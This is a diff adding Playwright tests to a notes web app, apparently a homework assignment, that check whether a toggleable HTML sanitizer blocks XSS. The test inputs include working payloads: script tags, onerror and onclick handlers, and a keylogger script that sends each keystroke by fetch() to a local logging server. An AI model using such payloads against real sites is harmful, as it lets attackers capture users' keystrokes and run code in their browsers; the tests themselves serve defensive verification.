@@ -936,3 +936,603 @@ test.describe('@caching Caching Tests', () => {
     expect(requestsAfterMove - requestsBeforeMove).toBeLessThan(5); // Allow some requests
   });
 });
+
+test.describe('@xss Rich Notes and XSS Security Tests - HW4', () => {
+  // Helper function to authenticate before XSS testing
+  async function authenticateUser(page: Page) {
+    const uniqueUsername = `xssuser_${Date.now()}`;
+    
+    // Create user
+    await page.goto('http://localhost:3000/create-user');
+    await page.fill('[data-testid="create_user_form_name"]', 'XSS Test User');
+    await page.fill('[data-testid="create_user_form_email"]', 'xss@test.com');
+    await page.fill('[data-testid="create_user_form_username"]', uniqueUsername);
+    await page.fill('[data-testid="create_user_form_password"]', 'testpass123');
+    await page.click('[data-testid="create_user_form_create_user"]');
+    
+    // Wait for navigation to complete
+    await page.waitForLoadState('networkidle', { timeout: 5000 });
+    
+    // Navigate to login if not already there
+    if (!page.url().includes('/login')) {
+      await page.goto('http://localhost:3000/login');
+    }
+    
+    // Login
+    await page.fill('[data-testid="login_form_username"]', uniqueUsername);
+    await page.fill('[data-testid="login_form_password"]', 'testpass123');
+    await page.click('[data-testid="login_form_login"]');
+    
+    // Wait for successful login
+    await page.waitForSelector('[data-testid="logout"]', { timeout: 5000 });
+    
+    return uniqueUsername;
+  }
+
+  test.describe('Rich Text Rendering', () => {
+    test('should render safe HTML formatting tags when sanitizer is ON', async ({ page }) => {
+      await authenticateUser(page);
+      await page.goto('http://localhost:3000');
+      
+      // Ensure sanitizer is ON
+      const sanitizerButton = page.locator('.sanitizer-button');
+      const sanitizerText = await sanitizerButton.textContent();
+      if (!sanitizerText?.includes('ON')) {
+        await sanitizerButton.click();
+        await page.waitForTimeout(1000); // Wait for sanitizer to toggle
+      }
+      
+      // Create a note with safe HTML
+      await page.click('[name="add_new_note"]');
+      await page.fill('[data-testid="input_new_note_title"]', 'Rich Text Test');
+      await page.fill('[data-testid="input_new_note_author_name"]', 'Test User');
+      await page.fill('[data-testid="input_new_note_content"]', '<b>Bold text</b> and <i>italic text</i> with <u>underlined text</u>');
+      
+      await page.waitForSelector('button:has-text("Save"):not([disabled])');
+      await page.click('button:has-text("Save")');
+      await waitForNotesLoad(page);
+      
+      // Find the note and verify HTML rendering
+      const note = page.locator('.note:has-text("Rich Text Test")').first();
+      await expect(note).toBeVisible();
+      
+      // Check that HTML tags are actually rendered as formatting
+      const boldElement = note.locator('b');
+      const italicElement = note.locator('i');
+      const underlineElement = note.locator('u');
+      
+      await expect(boldElement).toBeVisible();
+      await expect(italicElement).toBeVisible();
+      await expect(underlineElement).toBeVisible();
+      
+      await expect(boldElement).toHaveText('Bold text');
+      await expect(italicElement).toHaveText('italic text');
+      await expect(underlineElement).toHaveText('underlined text');
+    });
+
+    test('should render complex safe HTML structures', async ({ page }) => {
+      await authenticateUser(page);
+      await page.goto('http://localhost:3000');
+      
+      // Create note with complex HTML structure
+      await page.click('[name="add_new_note"]');
+      await page.fill('[data-testid="input_new_note_title"]', 'Complex HTML Test');
+      await page.fill('[data-testid="input_new_note_author_name"]', 'Test User');
+      await page.fill('[data-testid="input_new_note_content"]', 
+        '<p>Paragraph with <b>bold</b> and <i>italic</i></p><ul><li>List item 1</li><li>List item 2</li></ul><h2>Heading</h2>');
+      
+      await page.waitForSelector('button:has-text("Save"):not([disabled])');
+      await page.click('button:has-text("Save")');
+      await waitForNotesLoad(page);
+      
+      const note = page.locator('.note:has-text("Complex HTML Test")').first();
+      await expect(note).toBeVisible();
+      
+      // Verify complex structure is preserved
+      await expect(note.locator('p')).toBeVisible();
+      await expect(note.locator('ul')).toBeVisible();
+      await expect(note.locator('li')).toHaveCount(2);
+      await expect(note.locator('h2')).toBeVisible();
+      await expect(note.locator('h2')).toHaveText('Heading');
+    });
+
+    test('should preserve images with safe attributes', async ({ page }) => {
+      await authenticateUser(page);
+      await page.goto('http://localhost:3000');
+      
+      // Create note with image
+      await page.click('[name="add_new_note"]');
+      await page.fill('[data-testid="input_new_note_title"]', 'Image Test');
+      await page.fill('[data-testid="input_new_note_author_name"]', 'Test User');
+      await page.fill('[data-testid="input_new_note_content"]', 
+        '<p>Image below:</p><img src="https://via.placeholder.com/150" alt="Test image">');
+      
+      await page.waitForSelector('button:has-text("Save"):not([disabled])');
+      await page.click('button:has-text("Save")');
+      await waitForNotesLoad(page);
+      
+      const note = page.locator('.note:has-text("Image Test")').first();
+      await expect(note).toBeVisible();
+      
+      // Verify image is preserved with safe attributes
+      const image = note.locator('img');
+      await expect(image).toBeVisible();
+      await expect(image).toHaveAttribute('alt', 'Test image');
+      await expect(image).toHaveAttribute('src', 'https://via.placeholder.com/150');
+    });
+  });
+
+  test.describe('XSS Vulnerability when Sanitizer is OFF', () => {
+    test('should execute script tags when sanitizer is disabled', async ({ page }) => {
+      await authenticateUser(page);
+      await page.goto('http://localhost:3000');
+      
+      // Turn OFF sanitizer
+      const sanitizerButton = page.locator('.sanitizer-button');
+      const sanitizerText = await sanitizerButton.textContent();
+      if (sanitizerText?.includes('ON')) {
+        await sanitizerButton.click();
+        await page.waitForTimeout(1000); // Wait for toggle
+      }
+      
+      // Create note with script tag
+      await page.click('[name="add_new_note"]');
+      await page.fill('[data-testid="input_new_note_title"]', 'XSS Script Test');
+      await page.fill('[data-testid="input_new_note_author_name"]', 'Attacker');
+      await page.fill('[data-testid="input_new_note_content"]', 
+        '<p>Innocent content</p><script>window.xssTestExecuted = true; console.log("XSS script executed!");</script>');
+      
+      await page.waitForSelector('button:has-text("Save"):not([disabled])');
+      await page.click('button:has-text("Save")');
+      await page.waitForSelector('[name="add_new_note"]', { timeout: 5000 });
+      
+      // Check if script was executed
+      const xssExecuted = await page.evaluate(() => window.xssTestExecuted);
+      expect(xssExecuted).toBe(true);
+    });
+
+    test('should execute event handlers when sanitizer is disabled', async ({ page }) => {
+      await authenticateUser(page);
+      await page.goto('http://localhost:3000');
+      
+      // Turn OFF sanitizer
+      const sanitizerButton = page.locator('.sanitizer-button');
+      const sanitizerText = await sanitizerButton.textContent();
+      if (sanitizerText?.includes('ON')) {
+        await sanitizerButton.click();
+        await page.waitForTimeout(1000);
+      }
+      
+      // Create note with event handler
+      await page.click('[name="add_new_note"]');
+      await page.fill('[data-testid="input_new_note_title"]', 'Event Handler XSS');
+      await page.fill('[data-testid="input_new_note_author_name"]', 'Attacker');
+      await page.fill('[data-testid="input_new_note_content"]', 
+        '<p>Content</p><img src="invalid" onerror="window.eventXssExecuted = true; console.log(\'Event handler XSS\');">');
+      
+      await page.waitForSelector('button:has-text("Save"):not([disabled])');
+      await page.click('button:has-text("Save")');
+      await page.waitForSelector('[name="add_new_note"]', { timeout: 5000 });
+      
+      // Check if event handler was executed
+      const eventXssExecuted = await page.evaluate(() => window.eventXssExecuted);
+      expect(eventXssExecuted).toBe(true);
+    });
+
+    test('should demonstrate keylogger attack when sanitizer is OFF', async ({ page }) => {
+      await authenticateUser(page);
+      await page.goto('http://localhost:3000');
+      
+      // Start with clean logs
+      await page.request.delete('http://localhost:8000/logs');
+      
+      // Turn OFF sanitizer
+      const sanitizerButton = page.locator('.sanitizer-button');
+      const sanitizerText = await sanitizerButton.textContent();
+      if (sanitizerText?.includes('ON')) {
+        await sanitizerButton.click();
+        await page.waitForTimeout(1000);
+      }
+      
+      // Create note with keylogger payload
+      await page.click('[name="add_new_note"]');
+      await page.fill('[data-testid="input_new_note_title"]', 'Keylogger Attack');
+      await page.fill('[data-testid="input_new_note_author_name"]', 'Attacker');
+      await page.fill('[data-testid="input_new_note_content"]', `
+        <p>Innocent looking content</p>
+        <script>
+          console.log('Keylogger script injected');
+          document.addEventListener('keydown', function(e) {
+            fetch('http://localhost:8000/log', {
+              method: 'POST',
+              headers: {'Content-Type': 'application/json'},
+              body: JSON.stringify({
+                key: e.key,
+                timestamp: Date.now(),
+                page: window.location.href,
+                testId: 'keylogger-test'
+              }),
+              mode: 'cors'
+            }).catch(err => console.error('Keylog failed:', err));
+          });
+        </script>
+      `);
+      
+      await page.waitForSelector('button:has-text("Save"):not([disabled])');
+      await page.click('button:has-text("Save")');
+      await waitForNotesLoad(page);
+      
+      // Wait a bit for script to execute
+      await page.waitForTimeout(1000);
+      
+      // Type some keys to trigger keylogger
+      await page.keyboard.type('hello123');
+      await page.waitForTimeout(1000);
+      
+      // Check if keystrokes were logged
+      const logsResponse = await page.request.get('http://localhost:8000/logs');
+      const logsData = await logsResponse.json();
+      
+      expect(logsData.logs.length).toBeGreaterThan(0);
+      const testLogs = logsData.logs.filter(log => log.testId === 'keylogger-test');
+      expect(testLogs.length).toBeGreaterThan(0);
+      
+      // Verify some of the typed keys were captured
+      const capturedKeys = testLogs.map(log => log.key);
+      expect(capturedKeys).toContain('h');
+      expect(capturedKeys).toContain('e');
+      expect(capturedKeys).toContain('l');
+    });
+  });
+
+  test.describe('XSS Protection when Sanitizer is ON', () => {
+    test('should block script tags when sanitizer is enabled', async ({ page }) => {
+      await authenticateUser(page);
+      await page.goto('http://localhost:3000');
+      
+      // Ensure sanitizer is ON
+      const sanitizerButton = page.locator('.sanitizer-button');
+      const sanitizerText = await sanitizerButton.textContent();
+      if (!sanitizerText?.includes('ON')) {
+        await sanitizerButton.click();
+        await page.waitForTimeout(3000); // Wait for page reload
+      }
+      
+      // Create note with script tag
+      await page.click('[name="add_new_note"]');
+      await page.fill('[data-testid="input_new_note_title"]', 'Blocked Script Test');
+      await page.fill('[data-testid="input_new_note_author_name"]', 'Test User');
+      await page.fill('[data-testid="input_new_note_content"]', 
+        '<p>Safe content</p><script>window.blockedXssTest = true; alert("This should be blocked!");</script>');
+      
+      await page.waitForSelector('button:has-text("Save"):not([disabled])');
+      await page.click('button:has-text("Save")');
+      await waitForNotesLoad(page);
+      
+      // Verify script was not executed
+      const xssExecuted = await page.evaluate(() => window.blockedXssTest);
+      expect(xssExecuted).toBeFalsy();
+      
+      // Verify safe content is still displayed
+      const note = page.locator('.note:has-text("Blocked Script Test")').first();
+      await expect(note).toBeVisible();
+      await expect(note).toContainText('Safe content');
+    });
+
+    test('should block event handlers when sanitizer is enabled', async ({ page }) => {
+      await authenticateUser(page);
+      await page.goto('http://localhost:3000');
+      
+      // Ensure sanitizer is ON
+      const sanitizerButton = page.locator('.sanitizer-button');
+      const sanitizerText = await sanitizerButton.textContent();
+      if (!sanitizerText?.includes('ON')) {
+        await sanitizerButton.click();
+        await page.waitForTimeout(3000);
+      }
+      
+      // Create note with event handlers
+      await page.click('[name="add_new_note"]');
+      await page.fill('[data-testid="input_new_note_title"]', 'Blocked Event Test');
+      await page.fill('[data-testid="input_new_note_author_name"]', 'Test User');
+      await page.fill('[data-testid="input_new_note_content"]', 
+        '<p onclick="window.clickXssTest = true; alert(\'Blocked click!\')">Click me</p><img src="test.jpg" onerror="window.errorXssTest = true;">');
+      
+      await page.waitForSelector('button:has-text("Save"):not([disabled])');
+      await page.click('button:has-text("Save")');
+      await waitForNotesLoad(page);
+      
+      const note = page.locator('.note:has-text("Blocked Event Test")').first();
+      await expect(note).toBeVisible();
+      
+      // Try to trigger event handlers
+      await note.locator('p').click();
+      await page.waitForTimeout(500);
+      
+      // Verify events were not executed
+      const clickXssExecuted = await page.evaluate(() => window.clickXssTest);
+      const errorXssExecuted = await page.evaluate(() => window.errorXssTest);
+      expect(clickXssExecuted).toBeFalsy();
+      expect(errorXssExecuted).toBeFalsy();
+    });
+
+    test('should prevent keylogger injection when sanitizer is enabled', async ({ page }) => {
+      await authenticateUser(page);
+      await page.goto('http://localhost:3000');
+      
+      // Clear logs
+      await page.request.delete('http://localhost:8000/logs');
+      
+      // Ensure sanitizer is ON
+      const sanitizerButton = page.locator('.sanitizer-button');
+      const sanitizerText = await sanitizerButton.textContent();
+      if (!sanitizerText?.includes('ON')) {
+        await sanitizerButton.click();
+        await page.waitForTimeout(3000);
+      }
+      
+      // Try to inject keylogger
+      await page.click('[name="add_new_note"]');
+      await page.fill('[data-testid="input_new_note_title"]', 'Blocked Keylogger');
+      await page.fill('[data-testid="input_new_note_author_name"]', 'Test User');
+      await page.fill('[data-testid="input_new_note_content"]', `
+        <p>Innocent content</p>
+        <script>
+          document.addEventListener('keydown', function(e) {
+            fetch('http://localhost:8000/log', {
+              method: 'POST',
+              headers: {'Content-Type': 'application/json'},
+              body: JSON.stringify({
+                key: e.key,
+                timestamp: Date.now(),
+                testId: 'blocked-keylogger-test'
+              }),
+              mode: 'cors'
+            });
+          });
+        </script>
+      `);
+      
+      await page.waitForSelector('button:has-text("Save"):not([disabled])');
+      await page.click('button:has-text("Save")');
+      await waitForNotesLoad(page);
+      
+      // Wait for potential script execution
+      await page.waitForTimeout(1000);
+      
+      // Type keys to test if keylogger is active
+      await page.keyboard.type('protected123');
+      await page.waitForTimeout(1000);
+      
+      // Check that no keystrokes were logged from this test
+      const logsResponse = await page.request.get('http://localhost:8000/logs');
+      const logsData = await logsResponse.json();
+      
+      const blockedTestLogs = logsData.logs.filter(log => log.testId === 'blocked-keylogger-test');
+      expect(blockedTestLogs.length).toBe(0);
+    });
+  });
+
+  test.describe('Sanitizer Toggle Functionality', () => {
+    test('should toggle sanitizer state and show appropriate button text', async ({ page }) => {
+      await authenticateUser(page);
+      await page.goto('http://localhost:3000');
+      
+      const sanitizerButton = page.locator('.sanitizer-button');
+      
+      // Check initial state (should be ON by default)
+      await expect(sanitizerButton).toContainText('ON');
+      await expect(sanitizerButton).toHaveClass(/on/);
+      
+      // Toggle to OFF
+      await sanitizerButton.click();
+      await page.waitForTimeout(1000);
+      
+      await expect(sanitizerButton).toContainText('OFF');
+      await expect(sanitizerButton).toHaveClass(/off/);
+      
+      // Toggle back to ON (will reload page)
+      await sanitizerButton.click();
+      await page.waitForTimeout(4000); // Wait for reload
+      
+      const newSanitizerButton = page.locator('.sanitizer-button');
+      await expect(newSanitizerButton).toContainText('ON');
+      await expect(newSanitizerButton).toHaveClass(/on/);
+    });
+
+    test('should maintain sanitizer state across page navigation', async ({ page }) => {
+      await authenticateUser(page);
+      await page.goto('http://localhost:3000');
+      
+      // Turn sanitizer OFF
+      const sanitizerButton = page.locator('.sanitizer-button');
+      if ((await sanitizerButton.textContent())?.includes('ON')) {
+        await sanitizerButton.click();
+        await page.waitForTimeout(1000);
+      }
+      
+      // Navigate to different page
+      await page.click('button[name="next"]');
+      await waitForUIUpdate(page);
+      
+      // Check that sanitizer is still OFF
+      const newSanitizerButton = page.locator('.sanitizer-button');
+      await expect(newSanitizerButton).toContainText('OFF');
+    });
+
+    test('should show notification when toggling sanitizer', async ({ page }) => {
+      await authenticateUser(page);
+      await page.goto('http://localhost:3000');
+      
+      const sanitizerButton = page.locator('.sanitizer-button');
+      
+      // Toggle sanitizer and check for notification
+      await sanitizerButton.click();
+      
+      // Look for notification text
+      const notification = page.locator(':has-text("Sanitizer turned")');
+
+      await expect(notification).toBeVisible({ timeout: 1000 });
+    });
+  });
+
+  test.describe('Mixed Content and Edge Cases', () => {
+    test('should handle mixed safe and dangerous content appropriately', async ({ page }) => {
+      await authenticateUser(page);
+      await page.goto('http://localhost:3000');
+      
+      // Test with sanitizer ON
+      const sanitizerButton = page.locator('.sanitizer-button');
+      if (!(await sanitizerButton.textContent())?.includes('ON')) {
+        await sanitizerButton.click();
+        await page.waitForTimeout(3000);
+      }
+      
+      await page.click('[name="add_new_note"]');
+      await page.fill('[data-testid="input_new_note_title"]', 'Mixed Content Test');
+      await page.fill('[data-testid="input_new_note_author_name"]', 'Test User');
+      await page.fill('[data-testid="input_new_note_content"]', `
+        <p>Safe paragraph</p>
+        <b>Bold text</b>
+        <script>alert('dangerous script');</script>
+        <i>Italic text</i>
+        <img src="test.jpg" onerror="alert('dangerous event')">
+        <div onclick="alert('click')">Dangerous div</div>
+        <span>Safe span</span>
+      `);
+      
+      await page.waitForSelector('button:has-text("Save"):not([disabled])');
+      await page.click('button:has-text("Save")');
+      await waitForNotesLoad(page);
+      
+      const note = page.locator('.note:has-text("Mixed Content Test")').first();
+      await expect(note).toBeVisible();
+      
+      // Verify safe content is preserved
+      await expect(note.locator('p')).toContainText('Safe paragraph');
+      await expect(note.locator('b')).toContainText('Bold text');
+      await expect(note.locator('i')).toContainText('Italic text');
+      await expect(note.locator('span')).toContainText('Safe span');
+      
+      // Verify dangerous content is removed or neutralized
+      await expect(note.locator('script')).toHaveCount(0);
+      
+      // Check that no XSS was executed
+      const xssExecuted = await page.evaluate(() => {
+        return window.hasOwnProperty('xssTestMixed') || 
+               document.querySelector('script[innerHTML*="alert"]') !== null;
+      });
+      expect(xssExecuted).toBe(false);
+    });
+
+    test('should handle empty and malformed HTML gracefully', async ({ page }) => {
+      await authenticateUser(page);
+      await page.goto('http://localhost:3000');
+      
+      // Test with malformed HTML
+      await page.click('[name="add_new_note"]');
+      await page.fill('[data-testid="input_new_note_title"]', 'Malformed HTML Test');
+      await page.fill('[data-testid="input_new_note_author_name"]', 'Test User');
+      await page.fill('[data-testid="input_new_note_content"]', 
+        '<p>Unclosed paragraph<b>Unclosed bold<script>alert("malformed")</script>');
+      
+      await page.waitForSelector('button:has-text("Save"):not([disabled])');
+      await page.click('button:has-text("Save")');
+      await waitForNotesLoad(page);
+      
+      const note = page.locator('.note:has-text("Malformed HTML Test")').first();
+      await expect(note).toBeVisible();
+      
+      // Should handle gracefully without breaking the page
+      await expect(note).toContainText('Unclosed paragraph');
+      await expect(note).toContainText('Unclosed bold');
+      
+      // Verify no script execution
+      const xssExecuted = await page.evaluate(() => {
+        return document.querySelector('script[innerHTML*="malformed"]') !== null;
+      });
+      expect(xssExecuted).toBe(false);
+    });
+  });
+
+  test.describe('CRUD Operations with Rich Content', () => {
+    test('should preserve HTML formatting when editing notes', async ({ page }) => {
+      await authenticateUser(page);
+      await page.goto('http://localhost:3000');
+      
+      // Create note with HTML content
+      await page.click('[name="add_new_note"]');
+      await page.fill('[data-testid="input_new_note_title"]', 'HTML Edit Test');
+      await page.fill('[data-testid="input_new_note_author_name"]', 'Test User');
+      await page.fill('[data-testid="input_new_note_content"]', '<p>Original <b>bold</b> content</p>');
+      
+      await page.waitForSelector('button:has-text("Save"):not([disabled])');
+      await page.click('button:has-text("Save")');
+      await waitForNotesLoad(page);
+      
+      // Find and edit the note
+      const note = page.locator('.note:has-text("HTML Edit Test")').first();
+      const noteId = await note.getAttribute('data-testid');
+      
+      await page.click(`[data-testid="edit-${noteId}"]`);
+      
+      // Edit content with new HTML
+      await page.fill(`[data-testid="text_input-${noteId}"]`, '<p>Updated <i>italic</i> and <b>bold</b> content</p>');
+      await page.click(`[data-testid="text_input_save-${noteId}"]`);
+      
+      await page.waitForSelector(`[data-testid="text_input-${noteId}"]`, { state: 'detached' });
+      await waitForNotesLoad(page);
+      
+      // Verify updated HTML is rendered correctly
+      const updatedNote = page.locator(`.note[data-testid="${noteId}"]`);
+      await expect(updatedNote.locator('p')).toBeVisible();
+      await expect(updatedNote.locator('i')).toContainText('italic');
+      await expect(updatedNote.locator('b')).toContainText('bold');
+    });
+
+    test('should sanitize HTML content when editing if sanitizer is ON', async ({ page }) => {
+      await authenticateUser(page);
+      await page.goto('http://localhost:3000');
+      
+      // Ensure sanitizer is ON
+      const sanitizerButton = page.locator('.sanitizer-button');
+      if (!(await sanitizerButton.textContent())?.includes('ON')) {
+        await sanitizerButton.click();
+        await page.waitForTimeout(3000);
+      }
+
+      // Create note with safe content first
+      await page.click('[name="add_new_note"]');
+      await page.fill('[data-testid="input_new_note_title"]', 'Edit Sanitize Test');
+      await page.fill('[data-testid="input_new_note_author_name"]', 'Test User');
+      await page.fill('[data-testid="input_new_note_content"]', '<p>Original content</p>');
+      
+      await page.waitForSelector('button:has-text("Save"):not([disabled])');
+      await page.click('button:has-text("Save")');
+      await waitForNotesLoad(page);
+      
+      // Find and edit the note
+      const note = page.locator('.note:has-text("Edit Sanitize Test")').first();
+      const noteId = await note.getAttribute('data-testid');
+      
+      await page.click(`[data-testid="edit-${noteId}"]`);
+      
+      // Try to inject dangerous content during edit
+      await page.fill(`[data-testid="text_input-${noteId}"]`, 
+        '<p>Updated content</p><script>window.editXssTest = true;</script>');
+      await page.click(`[data-testid="text_input_save-${noteId}"]`);
+      
+      await page.waitForSelector(`[data-testid="text_input-${noteId}"]`, { state: 'detached' });
+      await waitForNotesLoad(page);
+      
+      // Verify script was not executed
+      const xssExecuted = await page.evaluate(() => (window as any).editXssTest);
+      expect(xssExecuted).toBeFalsy();
+      
+      // Verify safe content is preserved
+      const updatedNote = page.locator(`.note[data-testid="${noteId}"]`);
+      await expect(updatedNote).toContainText('Updated content');
+      await expect(updatedNote.locator('p')).toBeVisible();
+    });
+  });
+})
